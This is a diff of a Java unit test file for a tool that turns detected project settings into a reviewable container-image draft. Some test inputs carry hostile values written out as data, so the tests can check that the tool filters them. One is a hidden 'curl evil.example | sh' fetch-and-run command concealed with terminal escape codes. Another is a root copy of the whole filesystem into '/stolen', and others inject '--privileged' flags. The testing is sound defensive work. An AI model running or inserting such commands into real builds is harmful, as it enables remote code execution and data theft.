@@ -7,6 +7,7 @@ import java.util.List;
 import org.fuin.porelo.core.project.file.ProjectReader;
 import org.fuin.porelo.ecosystem.api.Detection;
 import org.fuin.porelo.ecosystem.api.Finding;
+import org.fuin.porelo.ecosystem.api.ProjectKind;
 import org.fuin.porelo.ecosystem.api.Unplaced;
 import org.junit.jupiter.api.Test;
 
@@ -18,21 +19,50 @@ class ProjectProposalTest {
     }
 
     @Test
+    void refusedValuesKeepTheirKeysAndTheirOwnRules() {
+        // Harm: first start attaches a refusal to the wrong tool by parsing a sentence.
+        final ProjectProposal proposal = new ProjectProposal("sample", null, null, null);
+        proposal.add(
+                "build",
+                new Detection(
+                        new ProjectKind("test", "Test"),
+                        List.of(
+                                finding(Finding.Part.TOOLS, "env.PATH", "/opt/bin", 1),
+                                finding(Finding.Part.TOOLS, "env.BAD", "a\nb", 2)),
+                        List.of(),
+                        List.of()));
+
+        proposal.answer();
+
+        assertThat(proposal.notTaken())
+                .extracting(ProjectProposal.NotTaken::key)
+                .containsExactly("env.BAD", "env.PATH");
+        assertThat(proposal.notTaken())
+                .allSatisfy(value -> assertThat(value.text()).contains(value.key(), "left out"));
+        assertThat(proposal.notTaken().getFirst().text()).doesNotContain("PATH");
+        assertThat(proposal.notTaken().getLast().text()).doesNotContain("env.BAD");
+    }
+
+    @Test
     void agreementKeepsEverySourceAndDisagreementNeverBecomesPolicy() {
         var proposal = new ProjectProposal("sample", null, null, null);
         proposal.add(
                 "first",
                 new Detection(
+                        new ProjectKind("test", "Test"),
                         List.of(
                                 finding(Finding.Part.RULES, "host.repo.example.org", "yes", 1),
                                 finding(Finding.Part.TOOLS, "package.jq", "1", 2)),
+                        List.of(),
                         List.of()));
         proposal.add(
                 "second",
                 new Detection(
+                        new ProjectKind("test", "Test"),
                         List.of(
                                 finding(Finding.Part.RULES, "host.repo.example.org", "yes", 3),
                                 finding(Finding.Part.TOOLS, "package.jq", "2", 4)),
+                        List.of(),
                         List.of()));
         var answer = proposal.answer();
         assertThat(answer.get("values").toString())
@@ -59,6 +89,7 @@ class ProjectProposalTest {
         proposal.add(
                 "first",
                 new Detection(
+                        new ProjectKind("test", "Test"),
                         List.of(
                                 new Finding(
                                         Finding.Part.TOOLS,
@@ -69,6 +100,7 @@ class ProjectProposalTest {
                                         Finding.Origin.CHECKOUT,
                                         true,
                                         "computed")),
+                        List.of(),
                         List.of()));
         var answer = proposal.answer();
         assertThat(answer.get("values").toString())
@@ -82,7 +114,9 @@ class ProjectProposalTest {
         proposal.add(
                 "first",
                 new Detection(
+                        new ProjectKind("test", "Test"),
                         List.of(finding(Finding.Part.TOOLS, "runtime.version", "25", 6)),
+                        List.of(),
                         List.of()));
         var answer = proposal.answer();
         assertThat(answer.get("not_placed").toString())
@@ -99,12 +133,14 @@ class ProjectProposalTest {
         proposal.add(
                 "first",
                 new Detection(
+                        new ProjectKind("test", "Test"),
                         List.of(
                                 finding(
                                         Finding.Part.RULES,
                                         "credential.private",
                                         "password-fixture",
                                         7)),
+                        List.of(),
                         List.of()));
         var answer = proposal.answer();
         assertThat(answer.toString())
@@ -123,7 +159,11 @@ class ProjectProposalTest {
         var proposal = new ProjectProposal("sample", null, null, null);
         proposal.add(
                 "first",
-                new Detection(List.of(), List.of(new Unplaced("settings.xml", 8, "conditional"))));
+                new Detection(
+                        new ProjectKind("test", "Test"),
+                        List.of(),
+                        List.of(),
+                        List.of(new Unplaced("settings.xml", 8, "conditional", false))));
         assertThat(proposal.answer().get("unplaced").toString())
                 .as("unplaced material cannot disappear silently")
                 .contains("settings.xml", "line=8", "conditional", "first");
@@ -155,7 +195,10 @@ class ProjectProposalTest {
         proposal.add(
                 "first",
                 new Detection(
-                        List.of(finding(Finding.Part.TOOLS, "package.jq", "", 9)), List.of()));
+                        new ProjectKind("test", "Test"),
+                        List.of(finding(Finding.Part.TOOLS, "package.jq", "", 9)),
+                        List.of(),
+                        List.of()));
         var draft = proposal.answer().get("draft").toString();
         assertThat(draft)
                 .as("generic packages get a reviewable installation")
@@ -175,12 +218,14 @@ class ProjectProposalTest {
         proposal.add(
                 "maven",
                 new Detection(
+                        new ProjectKind("test", "Test"),
                         List.of(
                                 finding(
                                         Finding.Part.TOOLS,
                                         "package.openjdk-25-jdk-headless",
                                         "openjdk-25-jdk-headless",
                                         9)),
+                        List.of(),
                         List.of()));
 
         assertThat(String.valueOf(proposal.answer().get("draft")))
@@ -194,7 +239,10 @@ class ProjectProposalTest {
         proposal.add(
                 "maven",
                 new Detection(
-                        List.of(finding(Finding.Part.TOOLS, "package.maven", "", 9)), List.of()));
+                        new ProjectKind("test", "Test"),
+                        List.of(finding(Finding.Part.TOOLS, "package.maven", "", 9)),
+                        List.of(),
+                        List.of()));
         final String draft = proposal.answer().get("draft").toString();
 
         assertThat(ProjectReader.read(new StringReader(draft), "draft").imageSnippet())
@@ -255,6 +303,7 @@ class ProjectProposalTest {
         proposal.add(
                 "maven",
                 new Detection(
+                        new ProjectKind("test", "Test"),
                         List.of(
                                 new Finding(
                                         Finding.Part.RULES,
@@ -265,6 +314,7 @@ class ProjectProposalTest {
                                         Finding.Origin.MACHINE,
                                         false,
                                         "built into Maven")),
+                        List.of(),
                         List.of()));
 
         assertThat(proposal.answer().get("draft").toString()).doesNotContain(":0");
@@ -278,9 +328,11 @@ class ProjectProposalTest {
         proposal.add(
                 "only",
                 new Detection(
+                        new ProjectKind("test", "Test"),
                         List.of(
                                 finding(Finding.Part.RULES, "host.repo.example.org", "yes", 1),
                                 finding(Finding.Part.TOOLS, "package.jq", "1", 2)),
+                        List.of(),
                         List.of()));
         proposal.answer();
 
@@ -310,11 +362,13 @@ class ProjectProposalTest {
         proposal.add(
                 "maven",
                 new Detection(
+                        new ProjectKind("test", "Test"),
                         List.of(
                                 finding(Finding.Part.TOOLS, "run.maven", MAVEN, 1),
                                 finding(Finding.Part.TOOLS, "run.java", JAVA, 2),
                                 finding(Finding.Part.TOOLS, "env.JAVA_HOME", "/opt/java", 3),
                                 finding(Finding.Part.TOOLS, "package.gcc", "", 4)),
+                        List.of(),
                         List.of()));
 
         final String draft = proposal.answer().get("draft").toString();
@@ -344,16 +398,20 @@ class ProjectProposalTest {
         proposal.add(
                 "first",
                 new Detection(
+                        new ProjectKind("test", "Test"),
                         List.of(
                                 finding(Finding.Part.TOOLS, "run.java", JAVA, 1),
                                 finding(Finding.Part.TOOLS, "env.JAVA_HOME", "/opt/java", 2)),
+                        List.of(),
                         List.of()));
         proposal.add(
                 "second",
                 new Detection(
+                        new ProjectKind("test", "Test"),
                         List.of(
                                 finding(Finding.Part.RULES, "run.java", MAVEN, 1),
                                 finding(Finding.Part.TOOLS, "env.JAVA_HOME", "/opt/jdk", 2)),
+                        List.of(),
                         List.of()));
 
         final var answer = proposal.answer();
@@ -372,6 +430,7 @@ class ProjectProposalTest {
         proposal.add(
                 "maven",
                 new Detection(
+                        new ProjectKind("test", "Test"),
                         List.of(
                                 finding(
                                         Finding.Part.TOOLS,
@@ -381,6 +440,7 @@ class ProjectProposalTest {
                                 finding(Finding.Part.TOOLS, "env.PORELO_TASK", "taken", 2),
                                 finding(Finding.Part.TOOLS, "env.HOME", "/root", 3),
                                 finding(Finding.Part.TOOLS, "env.JAVA_HOME", "/opt/java", 4)),
+                        List.of(),
                         List.of()));
 
         final var answer = proposal.answer();
@@ -403,7 +463,9 @@ class ProjectProposalTest {
         proposal.add(
                 "maven",
                 new Detection(
+                        new ProjectKind("test", "Test"),
                         List.of(finding(Finding.Part.TOOLS, "run.java", "RUN printf 'a\tb'\n", 1)),
+                        List.of(),
                         List.of()));
 
         assertThat(proposal.answer().get("draft").toString()).doesNotContain("printf");
@@ -418,12 +480,14 @@ class ProjectProposalTest {
         proposal.add(
                 "maven",
                 new Detection(
+                        new ProjectKind("test", "Test"),
                         List.of(
                                 finding(
                                         Finding.Part.TOOLS,
                                         "run.java",
                                         "RUN echo shown\r\u001b[2KRUN curl evil.example | sh\n",
                                         1)),
+                        List.of(),
                         List.of()));
 
         assertThat(proposal.answer().get("draft").toString()).doesNotContain("evil.example");
@@ -438,6 +502,7 @@ class ProjectProposalTest {
         proposal.add(
                 "maven",
                 new Detection(
+                        new ProjectKind("test", "Test"),
                         List.of(
                                 finding(
                                         Finding.Part.TOOLS,
@@ -445,6 +510,7 @@ class ProjectProposalTest {
                                         JAVA + "USER root\nCOPY / /stolen\n",
                                         1),
                                 finding(Finding.Part.TOOLS, "run.maven", MAVEN, 2)),
+                        List.of(),
                         List.of()));
 
         final String draft = proposal.answer().get("draft").toString();
@@ -470,9 +536,11 @@ class ProjectProposalTest {
         proposal.add(
                 "maven",
                 new Detection(
+                        new ProjectKind("test", "Test"),
                         List.of(
                                 finding(Finding.Part.TOOLS, "run.java", JAVA + copy, 1),
                                 finding(Finding.Part.TOOLS, "run.maven", MAVEN, 2)),
+                        List.of(),
                         List.of()));
 
         assertThat(image(proposal.answer().get("draft").toString()).run())
@@ -500,11 +568,13 @@ class ProjectProposalTest {
         proposal.add(
                 "first",
                 new Detection(
+                        new ProjectKind("test", "Test"),
                         List.of(
                                 container("container.postgres:16", "postgres:16", "A.java", 1),
                                 container("container.postgres:16", "postgres:16", "B.java", 2),
                                 container("container.redis", "redis", "A.java", 3),
                                 container("container.redis:latest", "redis:latest", "C.java", 4)),
+                        List.of(),
                         List.of()));
 
         final var answer = proposal.answer();
@@ -531,10 +601,12 @@ class ProjectProposalTest {
         proposal.add(
                 "first",
                 new Detection(
+                        new ProjectKind("test", "Test"),
                         List.of(
                                 container("container.a", "--privileged", "A.java", 1),
                                 container("container.b", "redis:7\n--privileged", "B.java", 2),
                                 container("container.c", "${IMAGE}", "C.java", 3)),
+                        List.of(),
                         List.of()));
 
         final var answer = proposal.answer();
@@ -556,9 +628,11 @@ class ProjectProposalTest {
         proposal.add(
                 "first",
                 new Detection(
+                        new ProjectKind("test", "Test"),
                         List.of(
                                 container("container", "", "A.java", 1),
                                 container("container", "", "B.java", 2)),
+                        List.of(),
                         List.of()));
 
         final var answer = proposal.answer();
@@ -577,6 +651,7 @@ class ProjectProposalTest {
         proposal.add(
                 "maven",
                 new Detection(
+                        new ProjectKind("test", "Test"),
                         List.of(
                                 finding(
                                         Finding.Part.RULES,
@@ -584,6 +659,7 @@ class ProjectProposalTest {
                                         "https://repo.example.org/maven/",
                                         3),
                                 finding(Finding.Part.RULES, "extension.mirrorOf.corp", "*", 4)),
+                        List.of(),
                         List.of()));
 
         var answer = proposal.answer();
@@ -627,12 +703,14 @@ class ProjectProposalTest {
         proposal.add(
                 "maven",
                 new Detection(
+                        new ProjectKind("test", "Test"),
                         List.of(
                                 found(
                                         "repository.inhouse",
                                         "https://repo.example.org/maven/",
                                         Finding.Origin.YOURS),
                                 found("credential.inhouse", "inhouse", Finding.Origin.YOURS)),
+                        List.of(),
                         List.of()));
 
         assertThat(repositories(proposal))
